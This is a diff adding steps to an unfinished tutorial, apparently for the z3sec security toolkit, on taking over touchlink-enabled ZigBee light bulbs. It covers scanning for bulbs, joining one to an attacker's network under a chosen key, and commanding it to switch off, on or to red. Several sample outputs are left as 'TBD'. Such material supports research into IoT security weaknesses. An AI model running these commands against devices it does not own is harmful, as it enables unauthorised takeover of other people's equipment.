@@ -1,11 +1,84 @@
 [UNDER CONSTRUCTION]
 
-This tutorial describes a way to take-over ZigBee-certified light bulbs. The goal is to join the bulb to the network of the attacker and to change the color of the light to red.
+This tutorial describes a way to take-over ZigBee-certified light bulbs. The goal is to join the bulb, denoted as target, to the network of the attacker. In the second step, we want to change the color of the light to red (assuming that the bulb supports colored light).
 
-## Join to the Attackers Network
+## Scan for Targets
 
 First of all, scan for touchlink-enabled devices: 
 
 `z3sec_touchlink --sdr -c all scan`
 
 Then select the target device.
+
+## Join Target to the Attackers Network
+
+To join the target device to the attackers network, please run following command:
+
+`z3sec_touchlink --sdr -c <ch> join --channel_new 26 --pan_id_new 0xABCD --network_key BAD1CECAFEFEED8BEEFD00DEB00BFA11`
+
+This command scans for the target on channel <ch>, and if a device was found, joins the device to the network with PAN ID 0xABCD on channel 26 and sets the network key to 0xBAD1CECAFEFEED8BEEFD00DEB00BFA11. The new configuration (channel, PAN ID, network Key) can be freely chosen.
+
+## Control the Target
+
+In order to control the target, use following command:
+
+`z3sec_control --sdr --channel 26 --pan_id 0xABCD --nwk_key BAD1CECAFEFEED8BEEFD00DEB00BFA11`
+
+Please note that the parameters have to match the configuration of the attackers network.
+
+Now, a Scapy interface opens that should look similar to this:
+
+```
+TBD
+```
+### Show Available Devices of the Network
+
+To show a list of all available device, please enter:
+
+`>>> show()`
+
+It might be necessary to wait 1-2 minutes after power up before running this command.
+
+The output should look like this:
+
+```
+TBD
+```
+
+### Create Phantom Device
+
+A phantom device might be needed if there is not other device in the network except the target. The phantom device can be seen as a virtual device that sends the commands to the target.
+
+To create a phantom device, please run following command:
+
+`>>> create_phantom_device(0)`
+
+The output should look like this:
+
+```
+TBD
+```
+
+### Turn Target On and Off
+
+Now, we want to turn the target on and off.
+
+Turn off:
+
+`>>> send(0,1,0, pkt_off)`
+
+Turn on:
+
+'>>> send(0,1,0, pkt_on)'
+
+If the target is not responding, please run this command multiple times.
+
+### Change Color of the Targets Light
+
+To change the color of the target, please run following command:
+
+`>>> send(0,1,0, pkt_red)`
+
+The command `pkt_red` can also be substituted with `pkt_blue` and `pkt_green`. Further colors can be manually added in ´FILENAME´. 
+
+Please note that these commands only work for bulbs that support colored light.
